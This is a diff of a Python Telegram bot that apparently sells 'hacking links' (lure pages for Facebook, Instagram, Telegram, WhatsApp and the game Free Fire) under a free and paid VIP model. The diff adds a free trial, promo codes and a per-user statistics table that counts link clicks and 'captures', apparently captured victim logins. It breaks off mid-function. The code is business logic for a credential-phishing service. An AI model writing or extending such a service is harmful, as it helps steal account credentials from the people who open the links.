@@ -1,5 +1,4 @@
-# language: Python, file: bot_server.py, runtime: Python 3, target: Flask + pyTelegramBotAPI + SQLite
-import os, json, time, copy, uuid, base64, threading, re, sqlite3, requests
+import os, json, time, copy, uuid, base64, threading, re, sqlite3, secrets, requests
 from datetime import datetime
 from flask import Flask, request, jsonify
 import telebot
@@ -41,6 +40,7 @@ FREE_PLATFORMS = {"facebook", "instagram", "telegram", "whatsapp"}
 FREE_INDEXES = {"freefire"}
 FREE_DAILY_SHORTEN_LIMIT = 5
 FREE_SAVED_POSTS_LIMIT = 3
+VIP_TRIAL_SECONDS = 86400  # 24 ساعة
 
 FREE_MENU_NOTICE = (
     "<b>⚠️ هذه النسخة مجانية وفيها بعض الأشياء فقط، لتفعيل النسخة المدفوعة VIP اكتب اشتراك أو مدفوع.</b>"
@@ -49,6 +49,7 @@ FREE_MENU_NOTICE = (
 MAIN_PLATFORMS_BTN = "🌐 روابط الاختراق 📵"
 MAIN_INDEXES_BTN = "🎮 إندكسات الاختراق"
 MAIN_POST_MAKER_BTN = "📝 منشئ المنشورات"
+MAIN_LINK_STATS_BTN = "📈 إحصائيات روابطي"
 MAIN_ADMIN_BTN = "⚙️ لوحة التحكم"
 SHORTEN_LINKS_BTN = "✂️ اختصار الروابط"
 CHANGE_INDEX_LOGO_BTN = "🖼️ تغيير صورة إندكس"
@@ -75,7 +76,6 @@ POST_CANCEL_BTN = "❌ إلغاء الإنشاء"
 
 WELCOME_BTN_DEV = "👨🏻‍🔧 مراسلة المطور"
 WELCOME_BTN_REQ_ACTIVATE_VIP = "🔱طلب او تفعيل النسخة VIP 🔱"
-SUB_BTN_LOCKED = "🔱طلب او تفعيل النسخة VIP 🔱"
 SUB_WORDS = {
     "اشتراك", "إشتراك", "الإشتراك", "اشتراك مدفوع", "إشتراك مدفوع",
     "مدفوع", "المدفوع", "vip", "VIP", "تفعيل", "طلب تفعيل"
@@ -155,6 +155,7 @@ UI_TEXTS = {
         "platforms_btn": MAIN_PLATFORMS_BTN,
         "indexes_btn": MAIN_INDEXES_BTN,
         "post_maker_btn": MAIN_POST_MAKER_BTN,
+        "link_stats_btn": MAIN_LINK_STATS_BTN,
         "shorten_btn": SHORTEN_LINKS_BTN,
         "change_logo_btn": CHANGE_INDEX_LOGO_BTN,
         "back_btn": BACK_MAIN_BTN,
@@ -207,6 +208,7 @@ UI_TEXTS = {
         "post_btn_edit_img": "🖼️ تعديل الصورة",
         "post_btn_edit_lnk": "🔗 تعديل الرابط",
         "post_btn_export": "📋 نسخة جاهزة للنشر",
+        "post_btn_preview_clean": "👁️ معاينة سريعة قبل الحفظ",
         "post_btn_update_save": "💾 تحديث الحفظ",
         "post_btn_delete": "🗑️ حذف المنشور",
         "post_btn_save": "💾 حفظ المنشور للرجوع إليه",
@@ -233,23 +235,18 @@ UI_TEXTS = {
             "<b>• ظهور وفتح جميع المنصات وجميع الإندكسات.</b>\n"
             "<b>• ظهور وفتح زر تغيير صور الإندكسات والشعارات.</b>\n"
             "<b>• اختصار الروابط وحفظ المنشورات بدون قيود.</b>\n\n"
-            "<b>💎 اختر وسيلة الدفع بالأسفل لطلب أو تفعيل النسخة VIP:</b>"
+            "<b>💎 اختر وسيلة الدفع بالأسفل أو جرّب VIP مجاناً لمدة 24 ساعة، أو أدخل كود التفعيل:</b>"
         ),
         "vip_locked_msg": (
             "<b>🔒 [ صلاحيات النسخة المدفوعة VIP ] 🔒</b>\n\n"
             "<b>♠ الميزة: {feature}</b>\n"
             "<b>⚠️ هذه الصلاحيات مخفية حالياً ولا تظهر للمستخدم إلا بعد الاشتراك وتفعيلها من طرف الإدارة.</b>\n"
             "<b>✨ بمجرد تفعيل صلاحيات VIP لحسابك ستظهر وتُفتح لك مباشرة تلقائياً.</b>\n\n"
-            "<b>🔱 مثال على صلاحيات الاشتراك VIP عند تفعيلها:</b>\n"
-            "<b>• ظهور وفتح جميع المنصات وجميع الإندكسات.</b>\n"
-            "<b>• ظهور وفتح زر تغيير صور الإندكسات والشعارات.</b>\n"
-            "<b>• اختصار الروابط وحفظ المنشورات المدمجة بدون قيود.</b>\n\n"
-            "<b>💎 اختر وسيلة الدفع بالأسفل لطلب أو تفعيل النسخة VIP:</b>"
+            "<b>💎 اختر وسيلة الدفع بالأسفل أو جرّب VIP مجاناً لمدة 24 ساعة:</b>"
         ),
         "vip_pay_msg": (
             "<b>🔱 [ {lbl} ] 🔱</b>\n\n<b>📌 وسيلة الدفع: {title}</b>\n<b>📝 التفاصيل:</b> {details}\n\n"
-            "<b>⚠️ يلزم إتمام الدفع ثم تفعيل صلاحيات النسخة VIP من قبل الأدمن لتظهر وتُفتح على حسابك.</b>\n"
-            "<b>♠ مثال على الصلاحيات عند التفعيل: ظهور وفتح جميع المنصات والإندكسات، تغيير الصور، والاختصار والحفظ غير المحدود.</b>"
+            "<b>⚠️ يلزم إتمام الدفع ثم تفعيل صلاحيات النسخة VIP من قبل الأدمن لتظهر وتُفتح على حسابك.</b>"
         ),
         "bot_not_avail_cb": "⛔ البوت غير متاح حالياً. أرسل كلمة اشتراك أو مدفوع.",
         "bot_locked_lbl": "مغلق حالياً لأمر طارئ",
@@ -278,10 +275,7 @@ UI_TEXTS = {
         "force_sub_done": "✅ تم التحقق من اشتراكك بنجاح! يمكنك الآن استخدام الأداة.",
     },
     "en": {
-        "choose_lang": (
-            "<b>🌐 اختر لغة البوت قبل البدء / Choose the bot language</b>\n\n"
-            "Choose your preferred language from the buttons below 👇"
-        ),
+        "choose_lang": "<b>🌐 اختر لغة البوت قبل البدء / Choose the bot language</b>\n\nChoose your preferred language from the buttons below 👇",
         "lang_saved": "✅ Bot language set to: <b>{lang_label}</b>",
         "welcome_title": "🃏 Welcome MY FRIEND 🃏",
         "name_lbl": "Name",
@@ -290,6 +284,7 @@ UI_TEXTS = {
         "platforms_btn": "🌐 Access Links 📵",
         "indexes_btn": "🎮 Game Indexes",
         "post_maker_btn": "📝 Post Maker",
+        "link_stats_btn": "📈 My Link Stats",
         "shorten_btn": "✂️ Shorten Links",
         "change_logo_btn": "🖼️ Change Index Logo",
         "back_btn": "⬅️ Back",
@@ -342,6 +337,7 @@ UI_TEXTS = {
         "post_btn_edit_img": "🖼️ Edit Photo",
         "post_btn_edit_lnk": "🔗 Edit Link",
         "post_btn_export": "📋 Copy-Ready Version",
+        "post_btn_preview_clean": "👁️ Quick Preview",
         "post_btn_update_save": "💾 Update Saved Post",
         "post_btn_delete": "🗑️ Delete Post",
         "post_btn_save": "💾 Save Post for Later",
@@ -360,8 +356,8 @@ UI_TEXTS = {
         "short_ask_url": "✂️ <b>Shorten Links</b>\n\nSend the link you want to shorten now:",
         "logo_pick_hdr": "🖼️ <b>Choose an index to change its image:</b>",
         "logo_set_hdr": "🖼️ <b>Change {name} image</b>\n\nSend the photo directly or its URL.",
-        "vip_sub_msg": "<b>🔱 [ VIP Subscription & Activation ] 🔱</b>\n\n<b>💎 Choose a payment method below to request or activate VIP:</b>",
-        "vip_locked_msg": "<b>🔒 [ VIP Feature Locked ] 🔒</b>\n\n<b>♠ Feature: {feature}</b>\n\n<b>💎 Choose a payment method below to request or activate VIP:</b>",
+        "vip_sub_msg": "<b>🔱 [ VIP Subscription & Activation ] 🔱</b>\n\n<b>💎 Choose a payment method, try 24h free trial, or enter a promo code:</b>",
+        "vip_locked_msg": "<b>🔒 [ VIP Feature Locked ] 🔒</b>\n\n<b>♠ Feature: {feature}</b>\n\n<b>💎 Choose a payment method or try 24h free VIP trial below:</b>",
         "vip_pay_msg": "<b>🔱 [ {lbl} ] 🔱</b>\n\n<b>📌 Method: {title}</b>\n<b>📝 Details:</b> {details}",
         "bot_not_avail_cb": "⛔ Bot is currently unavailable. Send اشتراك or مدفوع.",
         "bot_locked_lbl": "locked for an emergency",
@@ -381,309 +377,6 @@ UI_TEXTS = {
         "force_sub_not_done": "⚠️ You haven't joined all required channels yet.",
         "force_sub_done": "✅ Subscription verified! You can now use the tool.",
     },
-    "fr": {
-        "choose_lang": "<b>🌐 اختر لغة البوت قبل البدء / Choose the bot language</b>\n\nChoisissez votre langue 👇",
-        "lang_saved": "✅ Langue définie sur : <b>{lang_label}</b>",
-        "welcome_title": "🃏 Bienvenue MON AMI 🃏",
-        "name_lbl": "Nom",
-        "user_lbl": "Pseudo",
-        "pick_menu": "♠ Choisissez dans le menu ci-dessous 👇",
-        "platforms_btn": "🌐 Liens d'accès 📵",
-        "indexes_btn": "🎮 Index de jeux",
-        "post_maker_btn": "📝 Créateur de posts",
-        "shorten_btn": "✂️ Raccourcir liens",
-        "change_logo_btn": "🖼️ Changer logo index",
-        "back_btn": "⬅️ Retour",
-        "dev_btn": "👨🏻‍🔧 Contacter le développeur",
-        "vip_btn": "🔱 Demander ou activer VIP 🔱",
-        "platforms_hdr": "🌐 <b>Liens d'accès 📵</b>\n\nChoisissez une plateforme 👇",
-        "indexes_hdr": "🎮 <b>Index de jeux</b>\n\nChoisissez un index 👇",
-        "post_hdr": "📝 <b>Créateur de posts</b>\n\nCombinez <b>image + texte + lien</b>.",
-        "free_notice": "<b>⚠️ Version gratuite limitée. Pour activer VIP, écrivez اشتراك ou مدفوع.</b>",
-        "vip_limit_posts": "🔱 VIP : <b>Illimité</b>",
-        "free_limit_posts": "🆓 Limite gratuite : <b>{count}/{limit}</b> posts",
-        "post_new_btn": "➕ Nouveau post",
-        "post_saved_btn": "📂 Posts enregistrés",
-        "post_skip_btn": "⏭️ Passer cette étape",
-        "post_cancel_btn": "❌ Annuler",
-        "post_cancelled": "❌ Action annulée.",
-        "post_choose_ch": "📝 <b>Créer un post</b>\n\n1️⃣ Choisissez la plateforme 👇",
-        "post_ch_selected": "✅ Sélectionné : <b>{ch}</b>\n\n2️⃣ Envoyez la <b>photo</b> (ou lien) ou <b>⏭️ Passer cette étape</b> :",
-        "post_photo_need_url": "⚠️ Envoyez une photo ou un lien http, ou appuyez sur <b>⏭️ Passer cette étape</b>.",
-        "post_photo_ok": "✅ Photo reçue !\n\n3️⃣ Envoyez le <b>texte</b> :",
-        "post_ask_caption": "3️⃣ Envoyez le <b>texte</b> :",
-        "post_ask_link": "4️⃣ Envoyez le <b>lien</b> :",
-        "post_merged_ok": "✅ Post créé !",
-        "post_photo_updated": "✅ Photo mise à jour !",
-        "post_text_updated": "✅ Texte mis à jour !",
-        "post_link_updated": "✅ Lien mis à jour !",
-        "post_empty_list": "📂 <b>Posts enregistrés</b>\n\nAucun post enregistré.",
-        "post_list_hdr": "📂 <b>Posts enregistrés ({count})</b> 👇",
-        "post_no_title": "Sans titre",
-        "post_no_content": "Aucun contenu",
-        "post_platform_lbl": "Plateforme",
-        "post_status_lbl": "Statut",
-        "post_saved_st": "✅ Enregistré",
-        "post_draft_st": "📝 Brouillon",
-        "post_saved_toast": "💾 Enregistré !",
-        "post_saved_note": "💾 <b>Post enregistré !</b>",
-        "post_deleted_msg": "🗑️ Supprimé.",
-        "post_deleted_toast": "🗑️ Supprimé",
-        "post_not_found": "⚠️ Introuvable.",
-        "post_session_expired": "⚠️ Session expirée.",
-        "post_open_from_saved": "⚠️ Ouvrez depuis les enregistrés.",
-        "post_opened_toast": "📄 Ouvert",
-        "post_ready_copy": "📋 Prêt",
-        "post_edit_mode": "✏️ Édition",
-        "post_ask_new_caption": "✏️ Nouveau texte :",
-        "post_ask_new_photo": "🖼️ Nouvelle photo :",
-        "post_ask_new_link": "🔗 Nouveau lien :",
-        "post_btn_open_link": "🔗 Ouvrir le lien",
-        "post_btn_edit_txt": "✏️ Modifier texte",
-        "post_btn_edit_img": "🖼️ Modifier photo",
-        "post_btn_edit_lnk": "🔗 Modifier lien",
-        "post_btn_export": "📋 Version prête à copier",
-        "post_btn_update_save": "💾 Mettre à jour",
-        "post_btn_delete": "🗑️ Supprimer",
-        "post_btn_save": "💾 Enregistrer",
-        "post_btn_saved_list": "📂 Posts enregistrés",
-        "link_gen_title": "💀 <b>[ 𝗟𝗜𝗡𝗞 // 𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘𝗗 ]</b>",
-        "link_target_lbl": "Cible",
-        "link_shorten_hint": "<i>Utilisez (✂️ Raccourcir liens) ci-dessous.</i>",
-        "link_open_btn": "📋 Ouvrir le lien",
-        "short_loading": "⏳ Raccourcissement...",
-        "short_failed_use_direct": "⚠️ Échec du raccourcissement :\n🔗 <code>{link}</code>",
-        "short_rem_today": "\n<i>Restant aujourd'hui : {rem}/{limit}</i>",
-        "short_done": "✂️ <b>Lien raccourci :</b>\n\n🔗 <code>{short}</code>",
-        "short_open_btn": "📋 Ouvrir",
-        "short_failed": "⚠️ Échec.",
-        "short_invalid_url": "⚠️ URL invalide.",
-        "short_ask_url": "✂️ Envoyez le lien à raccourcir :",
-        "logo_pick_hdr": "🖼️ Choisissez un index :",
-        "logo_set_hdr": "🖼️ Changer l'image de {name}",
-        "vip_sub_msg": "<b>🔱 [ VIP ] 🔱</b>\n\n<b>💎 Choisissez un moyen de paiement :</b>",
-        "vip_locked_msg": "<b>🔒 [ VIP verrouillé ] 🔒</b>\n\n<b>♠ Fonctionnalité : {feature}</b>",
-        "vip_pay_msg": "<b>🔱 [ {lbl} ] 🔱</b>\n\n<b>📌 Moyen : {title}</b>\n<b>📝 Détails :</b> {details}",
-        "bot_not_avail_cb": "⛔ Bot indisponible.",
-        "bot_locked_lbl": "verrouillé",
-        "bot_maint_lbl": "en maintenance",
-        "bot_not_avail_msg": "<b>⚠️ Bot {lbl}.</b>",
-        "vip_toggle_open": "🔓 <b>VIP débloqué ✅</b>",
-        "vip_toggle_lock": "🔒 <b>VIP verrouillé ⛔</b>",
-        "feat_save_more_posts": "Plus de {limit} posts",
-        "feat_save_extra_posts": "Plus de {limit} posts",
-        "feat_unlimited_short": "Raccourcissement illimité",
-        "feat_change_index_logos": "Changer images index",
-        "feat_change_logos": "Changer images",
-        "feat_vip_all_ctrl": "Contrôle VIP",
-        "feat_platform_prefix": "Plateforme {name}",
-        "force_sub_hdr": "<b>📢 Abonnement obligatoire</b>\n\nRejoignez les canaux puis vérifiez 👇",
-        "force_sub_btn_check": "✅ J'ai rejoint",
-        "force_sub_not_done": "⚠️ Vous n'avez pas rejoint tous les canaux.",
-        "force_sub_done": "✅ Abonnement vérifié !",
-    },
-    "tr": {
-        "choose_lang": "<b>🌐 اختر لغة البوت قبل البدء / Choose the bot language</b>\n\nDil seçin 👇",
-        "lang_saved": "✅ Dil ayarlandı: <b>{lang_label}</b>",
-        "welcome_title": "🃏 Hoş Geldin DOSTUM 🃏",
-        "name_lbl": "İsim",
-        "user_lbl": "Kullanıcı adı",
-        "pick_menu": "♠ Menüden seçin 👇",
-        "platforms_btn": "🌐 Erişim Bağlantıları 📵",
-        "indexes_btn": "🎮 Oyun İndeksleri",
-        "post_maker_btn": "📝 Gönderi Oluşturucu",
-        "shorten_btn": "✂️ Bağlantı Kısalt",
-        "change_logo_btn": "🖼️ İndeks Logosu Değiştir",
-        "back_btn": "⬅️ Geri",
-        "dev_btn": "👨🏻‍🔧 Geliştiriciyle İletişim",
-        "vip_btn": "🔱 VIP İste veya Aktifleştir 🔱",
-        "platforms_hdr": "🌐 <b>Erişim Bağlantıları 📵</b> 👇",
-        "indexes_hdr": "🎮 <b>Oyun İndeksleri</b> 👇",
-        "post_hdr": "📝 <b>Gönderi Oluşturucu</b>",
-        "free_notice": "<b>⚠️ Ücretsiz sürüm. VIP için اشتراك veya مدفوع yazın.</b>",
-        "vip_limit_posts": "🔱 VIP: <b>Sınırsız</b>",
-        "free_limit_posts": "🆓 Sınır: <b>{count}/{limit}</b>",
-        "post_new_btn": "➕ Yeni Gönderi",
-        "post_saved_btn": "📂 Kayıtlı Gönderiler",
-        "post_skip_btn": "⏭️ Bu Adımı Atla",
-        "post_cancel_btn": "❌ İptal Et",
-        "post_cancelled": "❌ İptal edildi.",
-        "post_choose_ch": "1️⃣ Platform seçin 👇",
-        "post_ch_selected": "✅ <b>{ch}</b>\n\n2️⃣ Görsel gönderin veya <b>⏭️ Bu Adımı Atla</b>:",
-        "post_photo_need_url": "⚠️ Görsel veya http bağlantısı gönderin.",
-        "post_photo_ok": "✅ 3️⃣ Metin gönderin:",
-        "post_ask_caption": "3️⃣ Metin gönderin:",
-        "post_ask_link": "4️⃣ Bağlantı gönderin:",
-        "post_merged_ok": "✅ Hazır!",
-        "post_photo_updated": "✅ Güncellendi!",
-        "post_text_updated": "✅ Güncellendi!",
-        "post_link_updated": "✅ Güncellendi!",
-        "post_empty_list": "📂 Kayıtlı gönderi yok.",
-        "post_list_hdr": "📂 Kayıtlı Gönderiler ({count}) 👇",
-        "post_no_title": "Başlıksız",
-        "post_no_content": "İçerik yok",
-        "post_platform_lbl": "Platform",
-        "post_status_lbl": "Durum",
-        "post_saved_st": "✅ Kayıtlı",
-        "post_draft_st": "📝 Taslak",
-        "post_saved_toast": "💾 Kaydedildi!",
-        "post_saved_note": "💾 <b>Kaydedildi!</b>",
-        "post_deleted_msg": "🗑️ Silindi.",
-        "post_deleted_toast": "🗑️ Silindi",
-        "post_not_found": "⚠️ Bulunamadı.",
-        "post_session_expired": "⚠️ Süre doldu.",
-        "post_open_from_saved": "⚠️ Önce kayıtlılardan açın.",
-        "post_opened_toast": "📄 Açıldı",
-        "post_ready_copy": "📋 Hazır",
-        "post_edit_mode": "✏️ Düzenleme",
-        "post_ask_new_caption": "✏️ Yeni metin:",
-        "post_ask_new_photo": "🖼️ Yeni görsel:",
-        "post_ask_new_link": "🔗 Yeni bağlantı:",
-        "post_btn_open_link": "🔗 Bağlantıyı Aç",
-        "post_btn_edit_txt": "✏️ Metni Düzenle",
-        "post_btn_edit_img": "🖼️ Görseli Düzenle",
-        "post_btn_edit_lnk": "🔗 Bağlantıyı Düzenle",
-        "post_btn_export": "📋 Kopyalanabilir Sürüm",
-        "post_btn_update_save": "💾 Güncelle",
-        "post_btn_delete": "🗑️ Sil",
-        "post_btn_save": "💾 Kaydet",
-        "post_btn_saved_list": "📂 Kayıtlı Gönderiler",
-        "link_gen_title": "💀 <b>[ 𝗟𝗜𝗡𝗞 // 𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘𝗗 ]</b>",
-        "link_target_lbl": "Hedef",
-        "link_shorten_hint": "<i>(✂️ Bağlantı Kısalt) ile kısaltabilirsiniz.</i>",
-        "link_open_btn": "📋 Bağlantıyı Aç",
-        "short_loading": "⏳ Kısaltılıyor...",
-        "short_failed_use_direct": "⚠️ Kısaltılamadı:\n🔗 <code>{link}</code>",
-        "short_rem_today": "\n<i>Kalan: {rem}/{limit}</i>",
-        "short_done": "✂️ <b>Kısaltıldı:</b>\n\n🔗 <code>{short}</code>",
-        "short_open_btn": "📋 Aç",
-        "short_failed": "⚠️ Başarısız.",
-        "short_invalid_url": "⚠️ Geçerli bağlantı gönderin.",
-        "short_ask_url": "✂️ Bağlantı gönderin:",
-        "logo_pick_hdr": "🖼️ İndeks seçin:",
-        "logo_set_hdr": "🖼️ {name} görseli",
-        "vip_sub_msg": "<b>🔱 [ VIP ] 🔱</b>",
-        "vip_locked_msg": "<b>🔒 [ VIP Kilitli ] 🔒</b>\n\n<b>♠ Özellik: {feature}</b>",
-        "vip_pay_msg": "<b>🔱 [ {lbl} ] 🔱</b>\n\n<b>📌 Yöntem: {title}</b>\n<b>📝 Detaylar:</b> {details}",
-        "bot_not_avail_cb": "⛔ Kullanılamıyor.",
-        "bot_locked_lbl": "kilitli",
-        "bot_maint_lbl": "bakımda",
-        "bot_not_avail_msg": "<b>⚠️ Bot {lbl}.</b>",
-        "vip_toggle_open": "🔓 <b>VIP açıldı ✅</b>",
-        "vip_toggle_lock": "🔒 <b>VIP kilitlendi ⛔</b>",
-        "feat_save_more_posts": "{limit} üzeri gönderi",
-        "feat_save_extra_posts": "{limit} üzeri gönderi",
-        "feat_unlimited_short": "Sınırsız kısaltma",
-        "feat_change_index_logos": "İndeks görselleri",
-        "feat_change_logos": "Görseller",
-        "feat_vip_all_ctrl": "VIP kontrolü",
-        "feat_platform_prefix": "{name}",
-        "force_sub_hdr": "<b>📢 Zorunlu Kanal Aboneliği</b>\n\nKanallara katılın ve doğrulayın 👇",
-        "force_sub_btn_check": "✅ Katıldım",
-        "force_sub_not_done": "⚠️ Tüm kanallara henüz katılmadınız.",
-        "force_sub_done": "✅ Abonelik doğrulandı!",
-    },
-    "ru": {
-        "choose_lang": "<b>🌐 اختر لغة البوت قبل البدء / Choose the bot language</b>\n\nВыберите язык 👇",
-        "lang_saved": "✅ Язык: <b>{lang_label}</b>",
-        "welcome_title": "🃏 Добро пожаловать ДРУГ 🃏",
-        "name_lbl": "Имя",
-        "user_lbl": "Юзернейм",
-        "pick_menu": "♠ Выберите пункт меню 👇",
-        "platforms_btn": "🌐 Ссылки доступа 📵",
-        "indexes_btn": "🎮 Индексы игр",
-        "post_maker_btn": "📝 Конструктор постов",
-        "shorten_btn": "✂️ Сократить ссылки",
-        "change_logo_btn": "🖼️ Сменить логотип индекса",
-        "back_btn": "⬅️ Назад",
-        "dev_btn": "👨🏻‍🔧 Написать разработчику",
-        "vip_btn": "🔱 Запросить или активировать VIP 🔱",
-        "platforms_hdr": "🌐 <b>Ссылки доступа 📵</b> 👇",
-        "indexes_hdr": "🎮 <b>Индексы игр</b> 👇",
-        "post_hdr": "📝 <b>Конструктор постов</b>",
-        "free_notice": "<b>⚠️ Бесплатная версия. Для VIP напишите اشتراك или مدفوع.</b>",
-        "vip_limit_posts": "🔱 VIP: <b>Без ограничений</b>",
-        "free_limit_posts": "🆓 Лимит: <b>{count}/{limit}</b>",
-        "post_new_btn": "➕ Создать пост",
-        "post_saved_btn": "📂 Сохранённые посты",
-        "post_skip_btn": "⏭️ Пропустить шаг",
-        "post_cancel_btn": "❌ Отменить",
-        "post_cancelled": "❌ Отменено.",
-        "post_choose_ch": "1️⃣ Выберите платформу 👇",
-        "post_ch_selected": "✅ <b>{ch}</b>\n\n2️⃣ Отправьте <b>фото</b> или <b>⏭️ Пропустить шаг</b>:",
-        "post_photo_need_url": "⚠️ Отправьте фото или ссылку http.",
-        "post_photo_ok": "✅ 3️⃣ Отправьте текст:",
-        "post_ask_caption": "3️⃣ Отправьте текст:",
-        "post_ask_link": "4️⃣ Отправьте ссылку:",
-        "post_merged_ok": "✅ Готово!",
-        "post_photo_updated": "✅ Обновлено!",
-        "post_text_updated": "✅ Обновлено!",
-        "post_link_updated": "✅ Обновлено!",
-        "post_empty_list": "📂 Нет сохранённых постов.",
-        "post_list_hdr": "📂 Сохранённые посты ({count}) 👇",
-        "post_no_title": "Без названия",
-        "post_no_content": "Нет текста",
-        "post_platform_lbl": "Платформа",
-        "post_status_lbl": "Статус",
-        "post_saved_st": "✅ Сохранён",
-        "post_draft_st": "📝 Черновик",
-        "post_saved_toast": "💾 Сохранено!",
-        "post_saved_note": "💾 <b>Сохранено!</b>",
-        "post_deleted_msg": "🗑️ Удалено.",
-        "post_deleted_toast": "🗑️ Удалено",
-        "post_not_found": "⚠️ Не найдено.",
-        "post_session_expired": "⚠️ Сессия истекла.",
-        "post_open_from_saved": "⚠️ Откройте из сохранённых.",
-        "post_opened_toast": "📄 Открыто",
-        "post_ready_copy": "📋 Готово",
-        "post_edit_mode": "✏️ Редактирование",
-        "post_ask_new_caption": "✏️ Новый текст:",
-        "post_ask_new_photo": "🖼️ Новое фото:",
-        "post_ask_new_link": "🔗 Новая ссылка:",
-        "post_btn_open_link": "🔗 Открыть ссылку",
-        "post_btn_edit_txt": "✏️ Изменить текст",
-        "post_btn_edit_img": "🖼️ Изменить фото",
-        "post_btn_edit_lnk": "🔗 Изменить ссылку",
-        "post_btn_export": "📋 Версия для копирования",
-        "post_btn_update_save": "💾 Обновить",
-        "post_btn_delete": "🗑️ Удалить",
-        "post_btn_save": "💾 Сохранить",
-        "post_btn_saved_list": "📂 Сохранённые посты",
-        "link_gen_title": "💀 <b>[ 𝗟𝗜𝗡𝗞 // 𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘𝗗 ]</b>",
-        "link_target_lbl": "Цель",
-        "link_shorten_hint": "<i>Сократите кнопкой (✂️ Сократить ссылки).</i>",
-        "link_open_btn": "📋 Открыть ссылку",
-        "short_loading": "⏳ Сокращение...",
-        "short_failed_use_direct": "⚠️ Не удалось сократить:\n🔗 <code>{link}</code>",
-        "short_rem_today": "\n<i>Осталось: {rem}/{limit}</i>",
-        "short_done": "✂️ <b>Сокращено:</b>\n\n🔗 <code>{short}</code>",
-        "short_open_btn": "📋 Открыть",
-        "short_failed": "⚠️ Ошибка.",
-        "short_invalid_url": "⚠️ Неверная ссылка.",
-        "short_ask_url": "✂️ Отправьте ссылку:",
-        "logo_pick_hdr": "🖼️ Выберите индекс:",
-        "logo_set_hdr": "🖼️ Логотип {name}",
-        "vip_sub_msg": "<b>🔱 [ VIP ] 🔱</b>",
-        "vip_locked_msg": "<b>🔒 [ VIP заблокирован ] 🔒</b>\n\n<b>♠ Функция: {feature}</b>",
-        "vip_pay_msg": "<b>🔱 [ {lbl} ] 🔱</b>\n\n<b>📌 Способ: {title}</b>\n<b>📝 Детали:</b> {details}",
-        "bot_not_avail_cb": "⛔ Недоступно.",
-        "bot_locked_lbl": "закрыт",
-        "bot_maint_lbl": "на техработах",
-        "bot_not_avail_msg": "<b>⚠️ Бот {lbl}.</b>",
-        "vip_toggle_open": "🔓 <b>VIP открыт ✅</b>",
-        "vip_toggle_lock": "🔒 <b>VIP закрыт ⛔</b>",
-        "feat_save_more_posts": "Более {limit} постов",
-        "feat_save_extra_posts": "Более {limit} постов",
-        "feat_unlimited_short": "Безлимит сокращения",
-        "feat_change_index_logos": "Смена фото индексов",
-        "feat_change_logos": "Смена фото",
-        "feat_vip_all_ctrl": "Управление VIP",
-        "feat_platform_prefix": "{name}",
-        "force_sub_hdr": "<b>📢 Обязательная подписка</b>\n\nПодпишитесь на каналы ниже и нажмите проверить 👇",
-        "force_sub_btn_check": "✅ Я подписался",
-        "force_sub_not_done": "⚠️ Вы подписались не на все каналы.",
-        "force_sub_done": "✅ Подписка подтверждена!",
-    },
 }
 
 BOT_MODE = "open"
@@ -691,6 +384,7 @@ PENDING_ADMIN_EDIT = {}
 POST_BUILDER_STATE = {}
 LAST_GENERATED_LINK = {}
 AWAITING_SHORTEN_INPUT = set()
+AWAITING_PROMO_CODE = set()
 BROADCAST_LOCK = threading.Lock()
 ACTIVE_BROADCASTS = {}
 
@@ -750,6 +444,11 @@ def init_sqlite_storage():
             conn.execute("CREATE TABLE IF NOT EXISTS saved_posts (user_id TEXT PRIMARY KEY, posts_json TEXT NOT NULL)")
             conn.execute("CREATE TABLE IF NOT EXISTS business_connections (conn_id TEXT PRIMARY KEY, info_json TEXT NOT NULL)")
             conn.execute("CREATE TABLE IF NOT EXISTS force_channels (chat_ref TEXT PRIMARY KEY, title TEXT NOT NULL, invite_url TEXT NOT NULL, added_at TEXT NOT NULL)")
+            # جداول التعديلات 2 و 3
+            conn.execute("CREATE TABLE IF NOT EXISTS vip_promo_codes (code TEXT PRIMARY KEY, duration_seconds INTEGER, duration_label TEXT, max_uses INTEGER NOT NULL, used_count INTEGER NOT NULL, created_at TEXT)")
+            conn.execute("CREATE TABLE IF NOT EXISTS vip_promo_redemptions (code TEXT NOT NULL, user_id TEXT NOT NULL, redeemed_at TEXT, PRIMARY KEY (code, user_id))")
+            conn.execute("CREATE TABLE IF NOT EXISTS vip_trials (user_id TEXT PRIMARY KEY, activated_at TEXT NOT NULL)")
+            conn.execute("CREATE TABLE IF NOT EXISTS link_stats (user_id TEXT NOT NULL, page_key TEXT NOT NULL, clicks INTEGER NOT NULL DEFAULT 0, captures INTEGER NOT NULL DEFAULT 0, last_hit TEXT, PRIMARY KEY (user_id, page_key))")
             _migrate_legacy_json_if_empty(conn)
             conn.commit()
 
@@ -897,6 +596,117 @@ def save_json_dict(filepath, data):
             conn.commit()
 
 
+# ==========================================
+# دوال التعديل 2: أكواد التفعيل والفترة التجريبية
+# ==========================================
+def create_vip_promo_code(duration_seconds: int | None, duration_label: str, max_uses: int = 1, custom_code: str | None = None) -> dict:
+    init_sqlite_storage()
+    code = (custom_code or f"VIP-{secrets.token_hex(3).upper()}").strip().upper()
+    now_str = datetime.now().strftime("%Y-%m-%d %H:%M")
+    with DB_LOCK:
+        with get_db_connection() as conn:
+            conn.execute(
+                "INSERT OR REPLACE INTO vip_promo_codes (code, duration_seconds, duration_label, max_uses, used_count, created_at) VALUES (?, ?, ?, ?, 0, ?)",
+                (code, duration_seconds, duration_label, max(1, int(max_uses)), now_str),
+            )
+            conn.commit()
+    return {"code": code, "duration_seconds": duration_seconds, "duration_label": duration_label, "max_uses": max_uses, "used_count": 0, "created_at": now_str}
+
+
+def list_vip_promo_codes() -> list[dict]:
+    init_sqlite_storage()
+    with DB_LOCK:
+        with get_db_connection() as conn:
+            rows = conn.execute("SELECT code, duration_seconds, duration_label, max_uses, used_count, created_at FROM vip_promo_codes ORDER BY rowid DESC").fetchall()
+            return [dict(r) for r in rows]
+
+
+def delete_vip_promo_code(code: str) -> bool:
+    init_sqlite_storage()
+    with DB_LOCK:
+        with get_db_connection() as conn:
+            cur = conn.execute("DELETE FROM vip_promo_codes WHERE code = ?", (code.strip().upper(),))
+            conn.execute("DELETE FROM vip_promo_redemptions WHERE code = ?", (code.strip().upper(),))
+            conn.commit()
+            return cur.rowcount > 0
+
+
+def redeem_vip_promo_code(user_id: int, raw_code: str) -> tuple[bool, str]:
+    code = (raw_code or "").strip().upper()
+    if not code:
+        return False, "⚠️ أدخل كود التفعيل أولاً."
+    init_sqlite_storage()
+    with DB_LOCK:
+        with get_db_connection() as conn:
